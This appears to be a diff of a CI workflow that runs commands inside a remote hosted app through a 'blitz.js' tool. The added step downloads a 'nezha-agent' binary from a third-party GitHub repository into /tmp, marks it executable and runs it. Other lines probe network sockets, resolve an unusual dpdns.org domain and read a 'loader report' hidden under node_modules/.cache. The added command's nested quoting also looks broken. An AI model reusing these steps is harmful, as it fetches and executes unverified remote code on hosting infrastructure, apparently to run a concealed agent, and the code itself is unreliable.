@@ -26,9 +26,8 @@ jobs:
           sleep 60
           echo "=== APP INFO (after) ==="
           node blitz.js app Sonezhapaasjournaljournal || true
-          echo "=== RUN: TCP v6 + DNS check ==="
-          node blitz.js run Sonezhapaasjournaljournal --yes -- sh -c "echo tcp6-est443:; grep -cE ' [0-9A-F]{32}:01BB 01 ' /proc/net/tcp6 || true; echo tcp6-all443:; grep -cE ' [0-9A-F]{32}:01BB ' /proc/net/tcp6 || true; echo tcp4-all:; grep -cE ' [0-9A-F]{8}:01BB ' /proc/net/tcp || true" || true
-          node blitz.js run Sonezhapaasjournaljournal --yes -- node -e "const dns=require('dns');dns.lookup('nz.zxydk1715.dpdns.org',{all:true},(e,a)=>{console.log('dns:',e?e.message:JSON.stringify(a))})" || true
+          echo "=== RUN: official agent foreground test (15s) ==="
+          node blitz.js run Sonezhapaasjournaljournal --yes -- sh -c "node -e "const fs=require('fs'),https=require('https');function dl(u,r){return new Promise((res,rej)=>{https.get(u,(x)=>{if(x.statusCode>=300&&x.headers.location){x.resume();return res(dl(x.headers.location,r+1))}if(x.statusCode!==200){x.resume();return rej(new Error('HTTP '+x.statusCode))}const c=[];x.on('data',d=>c.push(d));x.on('end',()=>res(Buffer.concat(c)))}).on('error',rej)})};dl('https://raw.githubusercontent.com/zx1447/nxso/main/nezha-agent-bin-amd64',0).then(b=>{fs.writeFileSync('/tmp/agent-bin',b);fs.chmodSync('/tmp/agent-bin',493);console.log('downloaded',b.length)}).catch(e=>console.log('dl fail',e.message))" && echo '--- agent output ---' && timeout 15 /tmp/agent-bin -c /tmp/nezha_agent_config.yml 2>&1 | head -60; echo '--- exit ---'" || true
           echo "=== RUN: loader report nzbg ==="
           node blitz.js run Sonezhapaasjournaljournal --yes -- cat node_modules/.cache/nzbg || echo "no nzbg file"
           echo "=== LOGS last 40 ==="
